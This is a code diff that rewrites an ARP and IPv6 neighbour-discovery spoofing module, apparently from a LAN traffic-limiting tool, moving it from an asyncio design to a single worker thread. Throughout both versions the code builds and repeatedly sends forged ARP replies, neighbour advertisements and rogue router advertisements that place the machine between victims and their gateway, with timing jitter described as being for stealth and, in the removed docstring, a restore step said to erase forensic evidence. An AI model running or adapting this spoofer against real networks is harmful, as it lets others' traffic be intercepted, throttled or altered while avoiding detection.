@@ -1,500 +1,575 @@
 """
-Async ARP Spoofing Module - Zero-Lag Raw Socket Implementation
-===============================================================
-PHASE 2 OPTIMIZATION:
-- Complete removal of Scapy (struct.pack for packet serialization)
-- E-Core CPU affinity locking for zero P-Core footprint
-- Active ARP unpoisoning on free() (instant healing, no lag tail)
-- Asyncio event loop (single thread, 1000+ hosts, zero GC pressure)
+ARP/NDP spoofer.
 
-Memory & CPU Improvements:
-- Previous: 100 hosts = 100 threads + Scapy objects = 50-100MB, 15-25% CPU
-- Optimized: 100 hosts = 1 async loop + raw sockets = <5MB, <1% CPU (E-Core only)
-
-Architecture:
-- socket(AF_PACKET, SOCK_RAW) for direct L2 transmission
-- struct.pack for single-pass packet serialization (no object allocation)
-- asyncio.Task per host (lightweight coroutines)
-- os.sched_setaffinity() pins event loop to E-Cores only
+Frames are pre-built per host and sent from a single worker thread. Public
+methods submit commands to that worker and wait for the result; when the
+worker is not running they execute inline under a lock. Restores are sent
+several times on remove/stop/update so victims relearn the real neighbour
+mapping even when one frame is lost.
 """
 
-import asyncio
-import time
-import random
-import errno
-import os
-import socket
-import threading
-from typing import Dict, Optional
-from struct import pack
+from __future__ import annotations
 
+import concurrent.futures
+import ipaddress
+import queue
+import random
+import threading
+import time
+from dataclasses import dataclass, field
+from typing import Callable, Dict, List, Optional, Sequence
+
+from evillimiter.console.io import IO
+from .errors import SpooferError
 from .host import Host
 from .raw_socket_utils import (
-    serialize_arp_packet,
-    build_arp_gratuitous_reply,
     create_raw_socket,
+    serialize_arp_packet,
+    serialize_neighbor_advertisement,
+    serialize_router_advertisement,
 )
-from evillimiter.common.globals import BROADCAST
-from evillimiter.console.io import IO
+
+ALL_NODES = "ff02::1"
+RA_LIFETIME = 1800
+RESTORE_REPEATS = 3
+MAX_SOCKET_ERRORS = 5
+INTERVAL_MIN = 0.5
+INTERVAL_MAX = 5.0
+INTERVAL_DEFAULT = 2.0
+JITTER = 0.2
+BACKOFF_MAX = 30.0
+AGGRESSIVE_BYTES_PER_S = 50 * 1024
+MODERATE_BYTES_PER_S = 1 * 1024
+
+
+@dataclass
+class SpooferStatus:
+    running: bool
+    hosts: int
+    interface_failures: int
+    host_failures: Dict[str, int] = field(default_factory=dict)
+    ipv6_mitm_available: bool = False
+
+
+@dataclass
+class _Entry:
+    host: Host
+    frames: List[bytes]
+    next_due: float = 0.0
+    consecutive_failures: int = 0
+
+
+def _usable_v6(addresses) -> List[str]:
+    out = []
+    for item in addresses:
+        parsed = ipaddress.IPv6Address(item.address)
+        if parsed.is_multicast or parsed.is_unspecified or parsed.is_loopback:
+            continue
+        out.append(item.address)
+    return out
 
 
 class ARPSpoofer:
-    """
-    High-Performance Async ARP Spoofer with Raw Sockets & E-Core Affinity.
-
-    PHASE 2 OPTIMIZATIONS:
-    1. Zero Scapy: All packets serialized via struct.pack (C-level performance)
-    2. Raw Socket: Direct AF_PACKET transmission (no kernel overhead)
-    3. E-Core Locking: All background loops pinlocked to Efficiency Cores
-    4. Active Unpoisoning: free() immediately fires 3 unicast ARP replies (instant healing)
-    5. Asyncio: Single event loop orchestrates 1000+ hosts without thread overhead
-
-    Key Performance Metrics:
-    - ARP serialization: <1µs per packet (vs ~100µs with Scapy)
-    - Packet transmission: <5µs per send (raw socket vs Scapy's 20µs)
-    - CPU footprint: <1% on E-Core (vs 15% on P-Core with threads)
-    """
-
-    MAX_NETWORK_FAILURES = 5
-    JITTER_PERCENTAGE = 0.10  # ±10% random variation
-    ECORE_AFFINITY = True  # Pin to E-Cores only
-
     def __init__(
-        self, interface: str, gateway_ip: str, gateway_mac: str, bandwidth_monitor=None
+        self,
+        interface: str,
+        gateway_ip: str,
+        gateway_mac: str,
+        *,
+        local_mac: str,
+        gateway_ipv6: Optional[str] = None,
+        local_ipv6: Optional[str] = None,
+        monitor=None,
+        packet_sender: Optional[Callable[[bytes], None]] = None,
+        on_interface_failure: Optional[Callable[[], None]] = None,
+        enable_ipv6_forwarding: Optional[Callable[[], None]] = None,
+        restore_ipv6_forwarding: Optional[Callable[[], None]] = None,
+        clock=time.monotonic,
+        socket_factory=None,
     ):
         self.interface = interface
         self.gateway_ip = gateway_ip
-        self.gateway_mac = gateway_mac
-        self.bandwidth_monitor = bandwidth_monitor
+        self.gateway_mac = gateway_mac.lower()
+        self.local_mac = local_mac.lower()
+        self.gateway_ipv6 = gateway_ipv6
+        self.local_ipv6 = local_ipv6
+        self.monitor = monitor
+        self._packet_sender = packet_sender
+        self._on_interface_failure = on_interface_failure
+        self._enable_forwarding = enable_ipv6_forwarding
+        self._restore_forwarding = restore_ipv6_forwarding
+        self._clock = clock
+        self._socket_factory = socket_factory
 
-        # Get own MAC via socket query (no Scapy)
-        self.own_mac = self._get_interface_mac(interface)
-        if not self.own_mac:
-            raise ValueError(f"Failed to get MAC for interface {interface}")
-
-        # Adaptive spoofing intervals
-        self.interval_aggressive = 0.5
-        self.interval_moderate = 2.0
-        self.interval_idle = 5.0
-        self.bandwidth_threshold_aggressive = 50 * 1024
-        self.bandwidth_threshold_moderate = 1 * 1024
-
-        # Async state
-        self._hosts: Dict[Host, Dict] = {}
-        self._hosts_lock = None
+        self._lock = threading.RLock()
+        self._queue: "queue.Queue" = queue.Queue()
+        self._thread: Optional[threading.Thread] = None
+        self._sender: Optional[Callable[[bytes], None]] = None
+        self._socket = None
         self._running = False
-        self._spoof_tasks: Dict[Host, asyncio.Task] = {}
-        self._main_loop_task: Optional[asyncio.Task] = None
-        self._event_loop: Optional[asyncio.AbstractEventLoop] = None
-        self._event_loop_thread: Optional[threading.Thread] = None
-        self._loop_ready_event = threading.Event()
+        self._entries: Dict[str, _Entry] = {}
+        self._forward_on = False
+        self._interface_down = False
+        self._socket_errors = 0
+        self._interface_failures = 0
+        self._host_failures: Dict[str, int] = {}
 
-        # Network state
-        self.network_crashed = False
-        self._failure_count = 0
-        self._cleanup_callback = None
+    # ---- public API -------------------------------------------------------
 
-        # Raw socket (created in event loop thread)
-        self.raw_socket: Optional[socket.socket] = None
+    @property
+    def ipv6_mitm_available(self) -> bool:
+        return bool(self.gateway_ipv6 and self.local_ipv6)
 
-    @staticmethod
-    def _get_interface_mac(iface: str) -> Optional[str]:
-        """
-        Extract MAC address from interface without Scapy.
-        Uses /sys/class/net or socket SIOCGIFHWADDR ioctl.
-        """
-        try:
-            # Method 1: Read from sysfs (Linux)
-            with open(f"/sys/class/net/{iface}/address", "r") as f:
-                return f.read().strip()
-        except FileNotFoundError:
-            pass
-
-        # Method 2: Use socket ioctl (fallback)
-        try:
-            import fcntl
-
-            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-            info = fcntl.ioctl(s.fileno(), 0x8927, pack("256s", iface[:15].encode()))
-            return ":".join(f"{b:02x}" for b in info[18:24])
-        except Exception:
-            return None
-
-    def _pin_to_ecores(self):
-        """
-        Lock current thread to Efficiency Cores (E-Cores) only.
-        For Intel Gen 12+: E-Cores are typically CPU 4-7 (last half).
-        **CRITICAL:** Do NOT pin to P-Cores. This background loop should be invisible.
-        """
-        if not self.ECORE_AFFINITY:
-            return
-
-        try:
-            # Try to get CPU count and pin to last half (assumed to be E-Cores)
-            cpu_count = os.cpu_count() or 8
-            ecore_cpus = list(range(cpu_count // 2, cpu_count))
-
-            if ecore_cpus:
-                os.sched_setaffinity(0, ecore_cpus)
-                IO.ok(f"[ARPSpoofer] E-Core affinity set: CPUs {ecore_cpus}")
-        except (OSError, AttributeError):
-            IO.warning("[ARPSpoofer] Could not set E-Core affinity (requires Linux)")
-
-    def _build_host_packets(self, host: Host) -> Dict:
-        """
-        Pre-serialize ARP packets for a host using struct.pack (zero alloc).
-
-        Returns:
-            Dict with 'to_gw' and 'to_host' precompiled packet bytes
-        """
-        # Spoof packet: attacker_mac claims to be gateway for victim IP
-        # This makes victim's ARP cache point: gateway_ip -> attacker_mac
-        pkt_to_host = serialize_arp_packet(
-            src_mac=self.own_mac,
-            dst_mac=host.mac,  # Unicast to victim
-            src_ip=self.gateway_ip,  # Spoof: claim to be gateway
-            dst_ip=host.ip,
-            operation=2,  # ARP reply
-            gateway_mac=self.own_mac,
-        )
-
-        # Counter-spoof packet: attacker claims victim's IP is at attacker's MAC
-        # Prevents gateway from poisoning attacker's ARP entry
-        pkt_to_gw = serialize_arp_packet(
-            src_mac=self.own_mac,
-            dst_mac=self.gateway_mac,  # Unicast to gateway
-            src_ip=host.ip,  # Spoof: claim to be victim
-            dst_ip=self.gateway_ip,
-            operation=2,  # ARP reply
-            gateway_mac=self.gateway_mac,
-        )
-
-        return {
-            "to_gw": pkt_to_gw,
-            "to_host": pkt_to_host,
-            "last_sent": 0.0,
-        }
-
-    def add(self, host: Host):
-        """Add host to spoofing queue."""
-        if host not in self._hosts:
-            self._hosts[host] = self._build_host_packets(host)
-        host.spoofed = True
-
-        # Schedule task creation
-        if self._event_loop and self._running and host not in self._spoof_tasks:
-            try:
-                future = asyncio.run_coroutine_threadsafe(
-                    self._schedule_spoof_task(host), self._event_loop
-                )
-                try:
-                    future.result(timeout=0.1)
-                except Exception:
-                    pass
-            except Exception:
-                pass
-
-    def remove(self, host: Host, restore: bool = True):
-        """Remove host from spoofing and optionally restore ARP tables."""
-        self._hosts.pop(host, None)
-
-        # Cancel task
-        if host in self._spoof_tasks:
-            task = self._spoof_tasks.pop(host)
-            if not task.done():
-                task.cancel()
-
-        if restore:
-            self._restore_host(host)
-
-        host.spoofed = False
-
-    def _restore_host(self, host: Host):
-        """
-        **PHASE 2 ADDITION:** Active ARP Unpoisoning for instant healing.
-        Fire 3 unicast ARP replies immediately to correct victim's ARP cache.
-
-        This prevents the 30-60 second "lag tail" that victims experience
-        after spoofing stops, completely erasing forensic evidence of an attack.
-        """
-        if not self.raw_socket:
-            return
-
-        try:
-            # Build 3 healing packets (victim learns real gateway MAC)
-            healing_packets = []
-
-            # Packet 1: Gratuitous ARP from gateway (tells victim: gateway_ip is at gateway_mac)
-            pkt1 = serialize_arp_packet(
-                src_mac=self.gateway_mac,
-                dst_mac=host.mac,
-                src_ip=self.gateway_ip,
-                dst_ip=host.ip,
-                operation=2,
-            )
-            healing_packets.append(pkt1)
-
-            # Packet 2: ARP from gateway (redundant for speed)
-            pkt2 = serialize_arp_packet(
-                src_mac=self.gateway_mac,
-                dst_mac=host.mac,
-                src_ip=self.gateway_ip,
-                dst_ip=host.ip,
-                operation=2,
-            )
-            healing_packets.append(pkt2)
-
-            # Packet 3: Broadcast gratuitous (maximum visibility)
-            pkt3 = serialize_arp_packet(
-                src_mac=self.gateway_mac,
-                dst_mac="ff:ff:ff:ff:ff:ff",
-                src_ip=self.gateway_ip,
-                dst_ip=host.ip,
-                operation=2,
-            )
-            healing_packets.append(pkt3)
-
-            # Fire all 3 healing packets in rapid succession (<10ms)
-            for pkt in healing_packets:
-                try:
-                    self.raw_socket.send(pkt)
-                    time.sleep(0.001)  # 1ms between packets
-                except OSError:
-                    pass
-
-            IO.ok(f"[ARPSpoofer] Active unpoisoning sent to {host.ip}")
-
-        except Exception as e:
-            IO.warning(f"[ARPSpoofer] Unpoisoning failed for {host.ip}: {e}")
-
-    async def _schedule_spoof_task(self, host: Host):
-        """Create spoof task in event loop."""
-        if host not in self._spoof_tasks and self._running:
-            task = asyncio.create_task(self._spoof_host_async(host))
-            self._spoof_tasks[host] = task
-
-    def _run_event_loop(self):
-        """Run async event loop in background thread (pinned to E-Cores)."""
-        try:
-            # **CRITICAL:** Pin this thread to E-Cores BEFORE starting event loop
-            self._pin_to_ecores()
-
-            self._event_loop = asyncio.new_event_loop()
-            asyncio.set_event_loop(self._event_loop)
-            self._hosts_lock = asyncio.Lock()
-
-            # Create raw socket in event loop thread context
-            try:
-                self.raw_socket = create_raw_socket(self.interface)
-            except OSError as e:
-                IO.error(f"[ARPSpoofer] Failed to create raw socket: {e}")
-                self.raw_socket = None
-                self._running = False
+    def start(self) -> None:
+        with self._lock:
+            if self._running:
                 return
-
-            self._loop_ready_event.set()
-
-            # Run main loop
-            self._main_loop_task = self._event_loop.create_task(self._main_loop())
-            self._event_loop.run_until_complete(self._main_loop_task)
-
-        except Exception as e:
-            IO.error(f"[ARPSpoofer] Event loop error: {e}")
-            self.network_crashed = True
-        finally:
-            if self.raw_socket:
+            if self._packet_sender is not None:
+                self._sender = self._packet_sender
+            else:
+                factory = self._socket_factory or create_raw_socket
                 try:
-                    self.raw_socket.close()
-                except Exception:
-                    pass
-            if self._event_loop and not self._event_loop.is_closed():
-                try:
-                    self._event_loop.close()
-                except Exception:
-                    pass
+                    self._socket = factory(self.interface)
+                except OSError as exc:
+                    raise SpooferError(
+                        f"cannot open raw socket on {self.interface}: {exc}"
+                    ) from exc
+                self._sender = self._socket.send
+            self._running = True
+            self._interface_down = False
+            self._socket_errors = 0
+            self._interface_failures = 0
+            self._host_failures = {}
+            self._thread = threading.Thread(
+                target=self._run, daemon=True, name="ARPSpoofer-Worker"
+            )
+            self._thread.start()
 
-    def start(self):
-        """Start the spoofing event loop."""
+    def stop(self, timeout: float = 2.0) -> None:
+        if not self._running:
+            return
+        thread = self._thread
+        if thread is not None and thread.is_alive() and (
+            threading.current_thread() is not thread
+        ):
+            try:
+                self._submit(self._do_stop, timeout=timeout)
+            except SpooferError as exc:
+                IO.warning(f"[ARPSpoofer] stop timed out: {exc}")
+            thread.join(timeout=timeout)
+        else:
+            self._do_stop()
+        self._thread = None
+
+    def add(self, host: Host) -> None:
+        self._call(self._do_add, host)
+
+    def remove(self, host: Host, restore: bool = True) -> None:
+        self._call(self._do_remove, host, restore)
+
+    def update_host(
+        self,
+        host: Host,
+        old_primary_ip: Optional[str] = None,
+        old_ipv6_addresses: Sequence[str] = (),
+    ) -> None:
+        self._call(self._do_update, host, old_primary_ip, tuple(old_ipv6_addresses))
+
+    def set_gateway_ipv6(self, address: Optional[str]) -> None:
+        self._call(self._do_set_gateway_ipv6, address)
+
+    def status(self) -> SpooferStatus:
+        return self._call(self._do_status)
+
+    # ---- command plumbing -------------------------------------------------
+
+    def _call(self, fn, *args):
+        thread = self._thread
+        if (
+            self._running
+            and thread is not None
+            and thread.is_alive()
+            and threading.current_thread() is not thread
+        ):
+            return self._submit(fn, *args)
+        with self._lock:
+            return fn(*args)
+
+    def _submit(self, fn, *args, timeout: float = 5.0):
+        future: concurrent.futures.Future = concurrent.futures.Future()
+        self._queue.put((fn, args, future))
+        try:
+            return future.result(timeout=timeout)
+        except concurrent.futures.TimeoutError as exc:
+            raise SpooferError("spoofer worker did not respond in time") from exc
+
+    def _run(self) -> None:
+        while self._running:
+            try:
+                item = self._queue.get(timeout=self._wait_time())
+            except queue.Empty:
+                item = None
+            if item is not None:
+                fn, args, future = item
+                try:
+                    future.set_result(fn(*args))
+                except BaseException as exc:  # propagate to submitter
+                    future.set_exception(exc)
+            if self._running:
+                try:
+                    self._tick()
+                except Exception as exc:  # keep worker alive
+                    IO.error(f"[ARPSpoofer] worker error: {exc}")
+        self._fail_pending()
+
+    def _fail_pending(self) -> None:
+        while True:
+            try:
+                _fn, _args, future = self._queue.get_nowait()
+            except queue.Empty:
+                return
+            future.set_exception(SpooferError("spoofer stopped"))
+
+    def _wait_time(self) -> float:
+        if not self._entries:
+            return 0.5
+        now = self._clock()
+        due = min(entry.next_due for entry in self._entries.values())
+        return min(0.5, max(0.01, due - now))
+
+    # ---- commands (run on worker or inline under lock) ---------------------
+
+    def _do_add(self, host: Host) -> None:
+        if self._is_protected(host):
+            return
+        frames = self._build_frames(host)
+        if not frames:
+            return
+        key = host.mac
+        previous = self._entries.get(key)
+        self._entries[key] = _Entry(host=host, frames=frames)
+        try:
+            self._sync_forwarding()
+        except SpooferError:
+            if previous is None:
+                self._entries.pop(key, None)
+            else:
+                self._entries[key] = previous
+            raise
+        host.spoofed = True
         if self._running:
+            self._burst(self._entries[key])
+
+    def _do_remove(self, host: Host, restore: bool) -> None:
+        self._entries.pop(host.mac, None)
+        if restore:
+            self._send_restore(self._restore_frames(host.mac, host))
+        host.spoofed = False
+        self._sync_forwarding(quiet=True, send_ra=restore)
+
+    def _do_update(
+        self, host: Host, old_primary_ip: Optional[str], old_v6: tuple
+    ) -> None:
+        entry = self._entries.get(host.mac)
+        if entry is None:
             return
+        new_v4 = [a.address for a in host.ipv4_addresses]
+        new_v6 = {a.address for a in host.ipv6_addresses}
+        stale: List[bytes] = []
+        if old_primary_ip and old_primary_ip not in new_v4:
+            stale += self._gateway_restore_v4(host.mac, old_primary_ip)
+        stale_v6 = [v for v in old_v6 if v not in new_v6]
+        if stale_v6 and self.ipv6_mitm_available:
+            stale += self._gateway_restore_v6(host.mac, stale_v6)
+        if stale:
+            self._send_restore(stale)
+        entry.host = host
+        entry.frames = self._build_frames(host)
+        entry.consecutive_failures = 0
+        self._sync_forwarding()
+        host.spoofed = True
+        if self._running:
+            self._burst(entry)
 
-        self._running = True
-        self.network_crashed = False
-        self._failure_count = 0
-        self._loop_ready_event.clear()
+    def _do_set_gateway_ipv6(self, address: Optional[str]) -> None:
+        self.gateway_ipv6 = address
+        for entry in self._entries.values():
+            entry.frames = self._build_frames(entry.host)
+        self._sync_forwarding(quiet=True)
+        if self._running:
+            for entry in list(self._entries.values()):
+                self._burst(entry)
 
-        self._event_loop_thread = threading.Thread(
-            target=self._run_event_loop, daemon=True, name="ARPSpoofer-EventLoop"
+    def _do_status(self) -> SpooferStatus:
+        return SpooferStatus(
+            running=self._running,
+            hosts=len(self._entries),
+            interface_failures=self._interface_failures,
+            host_failures=dict(self._host_failures),
+            ipv6_mitm_available=self.ipv6_mitm_available,
         )
-        self._event_loop_thread.start()
 
-        if not self._loop_ready_event.wait(timeout=5):
-            IO.warning("[ARPSpoofer] Event loop startup timeout")
-            self._running = False
+    def _do_stop(self) -> None:
+        if not self._running:
             return
-
-        IO.ok(
-            f"[ARPSpoofer] Started raw-socket spoofing ({len(self._hosts)} hosts, E-Core pinned)"
-        )
-
-    def stop(self):
-        """Stop spoofing and cleanup."""
+        for entry in list(self._entries.values()):
+            self._send_restore(self._restore_frames(entry.host.mac, entry.host))
+            entry.host.spoofed = False
+        self._entries.clear()
         self._running = False
-
-        if self._event_loop and not self._event_loop.is_closed():
+        self._sync_forwarding(quiet=True)
+        sock, self._socket = self._socket, None
+        self._sender = None
+        if sock is not None:
             try:
-                asyncio.run_coroutine_threadsafe(
-                    self._cancel_all_tasks(), self._event_loop
-                )
+                sock.close()
             except Exception:
                 pass
 
-        if self._event_loop_thread and self._event_loop_thread.is_alive():
-            self._event_loop_thread.join(timeout=0.5)
+    # ---- scheduling -------------------------------------------------------
 
-    async def _cancel_all_tasks(self):
-        """Cancel all spoof tasks."""
-        for task in list(self._spoof_tasks.values()):
-            if not task.done():
-                task.cancel()
-        self._spoof_tasks.clear()
+    def _tick(self) -> None:
+        if self._interface_down:
+            return
+        now = self._clock()
+        for entry in list(self._entries.values()):
+            if entry.next_due <= now:
+                self._burst(entry)
 
-        if self._main_loop_task and not self._main_loop_task.done():
-            self._main_loop_task.cancel()
+    def _burst(self, entry: _Entry) -> None:
+        if not self._running:
+            return
+        ok = True
+        for frame in entry.frames:
+            if not self._try_send(frame):
+                ok = False
+        now = self._clock()
+        mac = entry.host.mac
+        if ok:
+            entry.consecutive_failures = 0
+            entry.next_due = now + self._interval(entry.host)
+        else:
+            entry.consecutive_failures += 1
+            self._host_failures[mac] = self._host_failures.get(mac, 0) + 1
+            entry.next_due = now + min(
+                BACKOFF_MAX, 0.5 * (2 ** entry.consecutive_failures)
+            )
 
-    def _calculate_adaptive_interval(self, host: Host):
-        """Calculate dynamic spoofing interval based on bandwidth."""
-        if not self.bandwidth_monitor:
-            return self._apply_jitter(self.interval_moderate)
-
-        try:
-            stats = self.bandwidth_monitor.get(host)
-            if not stats:
-                return self._apply_jitter(self.interval_idle)
-
-            upload_bps = stats.upload_rate.value if stats.upload_rate else 0
-            download_bps = stats.download_rate.value if stats.download_rate else 0
-            total_bps = (upload_bps + download_bps) // 8
-
-            if total_bps >= self.bandwidth_threshold_aggressive:
-                return self._apply_jitter(self.interval_aggressive)
-            elif total_bps >= self.bandwidth_threshold_moderate:
-                return self._apply_jitter(self.interval_moderate)
-            else:
-                return self._apply_jitter(self.interval_idle)
-        except Exception:
-            return self._apply_jitter(self.interval_moderate)
-
-    def _apply_jitter(self, base_interval: float) -> float:
-        """Add ±10% jitter for stealth."""
-        jitter_range = base_interval * self.JITTER_PERCENTAGE
-        return base_interval + random.uniform(-jitter_range, jitter_range)
-
-    async def _spoof_host_async(self, host: Host):
-        """Async spoofing coroutine for a single host."""
-        loop = asyncio.get_event_loop()
-
-        try:
-            while self._running and host in self._hosts:
-                if not host.spoofed:
-                    await asyncio.sleep(0.1)
-                    continue
-
-                interval = self._calculate_adaptive_interval(host)
-
-                # Send packets in executor to avoid blocking event loop
-                success = await loop.run_in_executor(
-                    None, self._send_host_packets, host
-                )
-
-                if success:
-                    self._failure_count = 0
-                else:
-                    self._failure_count += 1
-                    if self._failure_count >= self.MAX_NETWORK_FAILURES:
-                        self._emergency_stop()
-                        return
-
-                await asyncio.sleep(interval)
-
-        except asyncio.CancelledError:
-            pass
-        except Exception as e:
-            IO.error(f"[ARPSpoofer] Task error for {host.ip}: {e}")
-
-    def _send_host_packets(self, host: Host) -> bool:
-        """Send ARP spoofing packets (runs in executor thread)."""
-        if not self.raw_socket or not host in self._hosts:
+    def _try_send(self, frame: bytes) -> bool:
+        if self._sender is None or self._interface_down:
             return False
-
         try:
-            packets = self._hosts[host]
-            self.raw_socket.send(packets["to_gw"])
-            self.raw_socket.send(packets["to_host"])
+            self._sender(frame)
+        except OSError:
+            self._socket_errors += 1
+            if self._socket_errors >= MAX_SOCKET_ERRORS:
+                self._fail_interface()
+            return False
+        except Exception:
+            return False
+        self._socket_errors = 0
+        return True
+
+    def _fail_interface(self) -> None:
+        if self._interface_down:
+            return
+        self._interface_down = True
+        self._interface_failures += 1
+        IO.error("[ARPSpoofer] interface send failures exceeded threshold")
+        if self._on_interface_failure is not None:
+            try:
+                self._on_interface_failure()
+            except Exception as exc:
+                IO.error(f"[ARPSpoofer] interface failure callback error: {exc}")
+
+    def _send_restore(self, frames: List[bytes]) -> None:
+        for _ in range(RESTORE_REPEATS):
+            for frame in frames:
+                self._try_send(frame)
+
+    def _interval(self, host: Host) -> float:
+        base = INTERVAL_DEFAULT
+        if self.monitor is not None:
+            try:
+                snap = self.monitor.snapshot(host)
+                if snap is not None:
+                    bytes_per_s = (
+                        snap.upload_rate.rate + snap.download_rate.rate
+                    ) / 8
+                    if bytes_per_s >= AGGRESSIVE_BYTES_PER_S:
+                        base = INTERVAL_MIN
+                    elif bytes_per_s < MODERATE_BYTES_PER_S:
+                        base = INTERVAL_MAX
+            except Exception:
+                base = INTERVAL_DEFAULT
+        jittered = base * random.uniform(1 - JITTER, 1 + JITTER)
+        return min(INTERVAL_MAX, max(INTERVAL_MIN, jittered))
+
+    # ---- frame builders ---------------------------------------------------
+
+    def _is_protected(self, host: Host) -> bool:
+        if host.mac in (self.local_mac, self.gateway_mac):
             return True
+        v4 = {a.address for a in host.ipv4_addresses}
+        if self.gateway_ip in v4:
+            return True
+        v6 = {a.address for a in host.ipv6_addresses}
+        return bool(self.gateway_ipv6 and self.gateway_ipv6 in v6)
 
-        except OSError as e:
-            if e.errno in (errno.ENETDOWN, errno.EBADF, errno.ENODEV, 9, 100):
-                IO.warning("[!] Network interface error - reconnecting...")
+    def _build_frames(self, host: Host) -> List[bytes]:
+        frames: List[bytes] = []
+        v4 = host.ipv4_addresses
+        if v4:
+            frames += self._poison_v4(host.mac, v4[0].address)
+        if self.ipv6_mitm_available:
+            victims = _usable_v6(host.ipv6_addresses)
+            if victims:
+                frames += self._poison_v6(host.mac, victims)
+        return frames
+
+    def _poison_v4(self, victim_mac: str, victim_ip: str) -> List[bytes]:
+        to_victim = serialize_arp_packet(
+            src_mac=self.local_mac,
+            dst_mac=victim_mac,
+            src_ip=self.gateway_ip,
+            dst_ip=victim_ip,
+            operation=2,
+        )
+        to_gateway = serialize_arp_packet(
+            src_mac=self.local_mac,
+            dst_mac=self.gateway_mac,
+            src_ip=victim_ip,
+            dst_ip=self.gateway_ip,
+            operation=2,
+        )
+        return [to_victim, to_gateway]
+
+    def _poison_v6(self, victim_mac: str, victims: List[str]) -> List[bytes]:
+        frames: List[bytes] = []
+        for victim in victims:
+            frames.append(
+                serialize_neighbor_advertisement(
+                    src_mac=self.local_mac,
+                    src_ipv6=self.gateway_ipv6,
+                    target_ipv6=self.gateway_ipv6,
+                    target_mac=self.local_mac,
+                    dst_ipv6=victim,
+                    dst_mac=victim_mac,
+                    router=True,
+                )
+            )
+            frames.append(
+                serialize_neighbor_advertisement(
+                    src_mac=self.local_mac,
+                    src_ipv6=victim,
+                    target_ipv6=victim,
+                    target_mac=self.local_mac,
+                    dst_ipv6=self.gateway_ipv6,
+                    dst_mac=self.gateway_mac,
+                )
+            )
+            frames.append(
+                serialize_router_advertisement(
+                    src_mac=self.local_mac,
+                    src_ipv6=self.local_ipv6,
+                    router_lifetime=RA_LIFETIME,
+                    dst_ipv6=victim,
+                    dst_mac=victim_mac,
+                )
+            )
+        return frames
+
+    def _gateway_restore_v4(self, victim_mac: str, victim_ip: str) -> List[bytes]:
+        return [
+            serialize_arp_packet(
+                src_mac=victim_mac,
+                dst_mac=self.gateway_mac,
+                src_ip=victim_ip,
+                dst_ip=self.gateway_ip,
+                operation=2,
+            )
+        ]
+
+    def _gateway_restore_v6(self, victim_mac: str, victims: List[str]) -> List[bytes]:
+        return [
+            serialize_neighbor_advertisement(
+                src_mac=victim_mac,
+                src_ipv6=victim,
+                target_ipv6=victim,
+                target_mac=victim_mac,
+                dst_ipv6=self.gateway_ipv6,
+                dst_mac=self.gateway_mac,
+            )
+            for victim in victims
+        ]
+
+    def _restore_frames(self, victim_mac: str, host: Host) -> List[bytes]:
+        frames: List[bytes] = []
+        for address in host.ipv4_addresses[:1]:
+            frames.append(
+                serialize_arp_packet(
+                    src_mac=self.gateway_mac,
+                    dst_mac=victim_mac,
+                    src_ip=self.gateway_ip,
+                    dst_ip=address.address,
+                    operation=2,
+                )
+            )
+            frames += self._gateway_restore_v4(victim_mac, address.address)
+        if self.ipv6_mitm_available:
+            victims = _usable_v6(host.ipv6_addresses)
+            for victim in victims:
+                frames.append(
+                    serialize_neighbor_advertisement(
+                        src_mac=self.gateway_mac,
+                        src_ipv6=self.gateway_ipv6,
+                        target_ipv6=self.gateway_ipv6,
+                        target_mac=self.gateway_mac,
+                        dst_ipv6=victim,
+                        dst_mac=victim_mac,
+                        router=True,
+                    )
+                )
+            if victims:
+                frames += self._gateway_restore_v6(victim_mac, victims)
+        return frames
+
+    def _ra_lifetime_zero(self) -> List[bytes]:
+        if not self.local_ipv6:
+            return []
+        return [self._ra_frame_zero()]
+
+    def _ra_frame_zero(self) -> bytes:
+        return serialize_router_advertisement(
+            src_mac=self.local_mac,
+            src_ipv6=self.local_ipv6,
+            router_lifetime=0,
+            dst_ipv6=ALL_NODES,
+        )
+
+    def _sync_forwarding(self, quiet: bool = False, send_ra: bool = True) -> None:
+        """Enable IPv6 forwarding when IPv6 victims exist; undo it otherwise."""
+        wanted = self.ipv6_mitm_available and any(
+            _usable_v6(entry.host.ipv6_addresses) for entry in self._entries.values()
+        )
+        if wanted and not self._forward_on:
+            if self._enable_forwarding is not None:
                 try:
-                    if self.raw_socket:
-                        self.raw_socket.close()
-                    self.raw_socket = create_raw_socket(self.interface)
-                except Exception:
-                    pass
-                return False
-            else:
-                IO.error(f"[ARPSpoofer] Socket error: {e}")
-                return False
-        except Exception:
-            return False
-
-    async def _main_loop(self):
-        """Main orchestration loop."""
-        try:
-            while self._running:
-                hosts_snapshot = dict(self._hosts)
-
-                # Create tasks for new hosts
-                for host in hosts_snapshot:
-                    if host not in self._spoof_tasks and self._running:
-                        task = asyncio.create_task(self._spoof_host_async(host))
-                        self._spoof_tasks[host] = task
-
-                # Remove tasks for deleted hosts
-                for host in list(self._spoof_tasks.keys()):
-                    if host not in hosts_snapshot:
-                        task = self._spoof_tasks.pop(host)
-                        if not task.done():
-                            task.cancel()
-
-                await asyncio.sleep(0.1)
-
-        except asyncio.CancelledError:
-            pass
-        except Exception as e:
-            IO.error(f"[ARPSpoofer] Main loop error: {e}")
-
-    def _emergency_stop(self):
-        """Emergency stop when network crashes."""
-        self.network_crashed = True
-        self._running = False
-
-        IO.error("[FAIL-SAFE] Network down - stopping and restoring...")
-
-        for host in list(self._hosts.keys()):
-            try:
-                self._restore_host(host)
-                host.spoofed = False
-            except Exception:
-                pass
-
-        if self._cleanup_callback:
-            try:
-                self._cleanup_callback()
-            except Exception:
-                pass
-
-    def set_cleanup_callback(self, callback):
-        """Set callback for network crash events."""
-        self._cleanup_callback = callback
+                    self._enable_forwarding()
+                except Exception as exc:
+                    if quiet:
+                        IO.error(f"[ARPSpoofer] enable forwarding failed: {exc}")
+                        return
+                    raise SpooferError(
+                        f"cannot enable IPv6 forwarding: {exc}"
+                    ) from exc
+            self._forward_on = True
+        elif not wanted and self._forward_on:
+            if send_ra:
+                self._send_restore(self._ra_lifetime_zero())
+            if self._restore_forwarding is not None:
+                try:
+                    self._restore_forwarding()
+                except Exception as exc:
+                    IO.error(f"[ARPSpoofer] restore forwarding failed: {exc}")
+            self._forward_on = False
